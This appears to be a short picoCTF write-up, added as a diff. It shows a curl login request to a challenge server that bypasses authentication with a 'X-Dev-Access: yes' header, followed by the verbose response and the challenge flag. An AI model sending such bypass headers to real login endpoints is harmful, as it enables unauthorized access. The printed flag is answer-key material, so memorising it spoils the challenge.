@@ -1,0 +1,29 @@
+From ths source, you'll see that you can add a header to bypass login
+
+
+curl -v -X POST -H 'X-Dev-Access: yes' -H 'Content-Type: application/json' -d '{"email":"ctf-player@picoctf.org","password":"admin"}' http://amiable-citadel.picoctf.net:55235/login
+* Host amiable-citadel.picoctf.net:55235 was resolved.
+* IPv6: (none)
+* IPv4: 3.23.68.152
+*   Trying 3.23.68.152:55235...
+* Connected to amiable-citadel.picoctf.net (3.23.68.152) port 55235
+> POST /login HTTP/1.1
+> Host: amiable-citadel.picoctf.net:55235
+> User-Agent: curl/8.7.1
+> Accept: */*
+> X-Dev-Access: yes
+> Content-Type: application/json
+> Content-Length: 53
+>
+* upload completely sent off: 53 bytes
+< HTTP/1.1 200 OK
+< X-Powered-By: Express
+< Content-Type: application/json; charset=utf-8
+< Content-Length: 127
+< ETag: W/"7f-M13C+i+9fprzttulBoOrVG4hpkc"
+< Date: Mon, 27 Oct 2025 02:50:42 GMT
+< Connection: keep-alive
+< Keep-Alive: timeout=5
+<
+* Connection #0 to host amiable-citadel.picoctf.net left intact
+{"success":true,"email":"ctf-player@picoctf.org","firstName":"pico","lastName":"player","flag":"picoCTF{brut4_f0rc4_cbb8faa7}"}%
